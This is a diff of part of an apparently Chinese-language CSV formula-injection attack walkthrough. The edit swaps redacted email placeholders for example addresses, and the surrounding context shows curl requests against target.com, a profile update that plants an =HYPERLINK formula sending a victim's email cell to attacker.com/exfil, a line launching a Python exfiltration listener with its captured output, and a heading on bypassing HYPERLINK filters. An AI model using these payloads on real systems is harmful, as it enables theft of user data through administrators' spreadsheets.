@@ -23,8 +23,8 @@ curl -i "http://target.com/api/users/export?format=csv"
 curl -s "http://target.com/api/users/export?format=csv" | head -5
 # 输出示例:
 # id,username,email,notes,created_at
-# 1,admin,<EMAIL-REDACTED>,管理员账号,2024-01-01
-# 2,user1,<EMAIL-REDACTED>,普通用户,2024-01-02
+# 1,admin,admin@target.com,管理员账号,2024-01-01
+# 2,user1,user1@target.com,普通用户,2024-01-02
 
 # 确认 notes 字段是用户可控的（用户可编辑备注）
 ```
@@ -69,7 +69,7 @@ curl -i -X PUT "http://target.com/api/users/profile" \
   -d '{"notes": "=HYPERLINK(\"http://attacker.com/exfil?data=\"&C2,\"点击查看详情\")"}'
 # 当管理员打开 CSV 时:
 # - C2 引用同行第 3 列（email）
-# - HYPERLINK 生成链接: http://attacker.com/exfil?data=<EMAIL-REDACTED>
+# - HYPERLINK 生成链接: http://attacker.com/exfil?data=admin@target.com
 # - 管理员点击链接 → email 被发送到攻击者服务器
 
 # 窃取多列数据（拼接）
@@ -132,8 +132,8 @@ HTTPServer(("0.0.0.0", 8080), ExfilHandler).serve_forever()
 python3 /data/user/work/exfil_server.py
 
 # 当管理员打开 CSV 时，日志将显示:
-# [+] 收到数据: {'data': ['<EMAIL-REDACTED>']}
-# [+] 收到数据: {'u': ['admin'], 'e': ['<EMAIL-REDACTED>'], 'd': ['1']}
+# [+] 收到数据: {'data': ['admin@target.com']}
+# [+] 收到数据: {'u': ['admin'], 'e': ['admin@target.com'], 'd': ['1']}
 ```
 
 **步骤 5：绕过 HYPERLINK 过滤**
